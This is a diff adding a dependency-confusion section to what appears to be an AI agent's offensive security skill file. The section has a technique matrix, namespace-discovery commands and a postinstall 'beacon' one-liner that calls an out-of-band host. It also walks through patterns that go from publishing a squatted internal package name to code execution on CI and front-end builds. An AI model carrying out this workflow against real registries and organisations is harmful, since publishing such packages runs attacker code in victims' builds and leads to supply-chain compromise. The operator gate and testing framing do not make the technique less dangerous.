@@ -65,6 +65,50 @@ state/deps/candidates.tsv                            names + registry + status
 - The agent drafts. The operator files. Never submit or share.
 - Prepare the package and exact fields, then stop at READY_FOR_OPERATOR_REVIEW.
 
+## TECHNIQUE MATRIX (deep)
+| Vector | Test | Command |
+|---|---|---|
+| Unclaimed name | public namespace check | `npm view NAME` / `pip index versions NAME` / `gem info NAME` |
+| Scope squat | check @scope/pkg unused | `npm view @scope/pkg` |
+| Typosquat | neighbours of real pkg | damerau/levenshtein list |
+| Resolver confusion | public preferred over private | lockfile + install logs |
+| Publish proof | benign postinstall beacon | `node -e "require('https').get('https://OAST/')"` |
+| Docker namespace | image repo unclaimed | `docker manifest inspect repo/img` |
+
+```bash
+# discovery
+grep -rhoE '"name": *"[^"]+"' package.json packages/*/package.json 2>/dev/null
+pip index versions INTERNAL_PKG 2>&1 | head
+npm view INTERNAL_PKG versions --json
+```
+
+## RECURSIVE HUB LOOP
+Each candidate -> typed row -> `aiyzen-hub feed`; re-read leads before the next namespace. A confirmed resolution -> `escalation-on-landing`; publish plan to operator (external action). Bound only after two full name-sweeps add nothing.
+
+## TOOL MAP
+| Tool | Use |
+|---|---|
+| npm view / pip index / gem info | namespace check |
+| lockfiles (package-lock, poetry.lock) | pin/resolver evidence |
+| trufflehog / gitleaks | leaked internal names |
+| OAST (interactsh) | publish beacon proof |
+| docker manifest inspect | container namespace |
+| git log / CI configs | private registry setup |
+
+## FAILURE MODES
+| Symptom | Cause | Fix |
+|---|---|---|
+| private pin in lockfile | resolver pinned | note low; try transitive dep |
+| name taken public same version | not confusion | check private-elsewhere |
+| publish blocked | no token | plan for operator |
+| beacon never fires | install skipped | target build that installs |
+
+## REAL-CASE PATTERNS
+- **npm internal pkg** leaked in JS: name unclaimed public -> publish higher version -> postinstall beacon on CI build -> RCE.
+- **PyPI private dep** with only private index in docs but public default in CI pip: public prefer -> confusion.
+- **Docker internal image** `registry.corp/lib` vs public `lib`: unpinned pull -> your image.
+- **Scoped package** `@corp/ui` unclaimed: publish -> front-end build imports attacker code.
+
 ## HANDOFF (mandatory)
 
 1. **Hub / Obsidian (auto-synced)** - the hub must reflect this skill's result before you yield. Run `python3 "$AIYZEN_ROOT"/scripts/skill_sync.py --target <t>` (the `vault-autosync` plugin also runs it on stop/session-idle, so it updates without being told). It writes the node to [[Work Hub]] and [[Targets/<target>/...]] with provenance (source + evidence). If a run ends without this, the NEXT skill's start gate `vault_guard.py` fails with an ERROR and a HINT to run skill_sync.
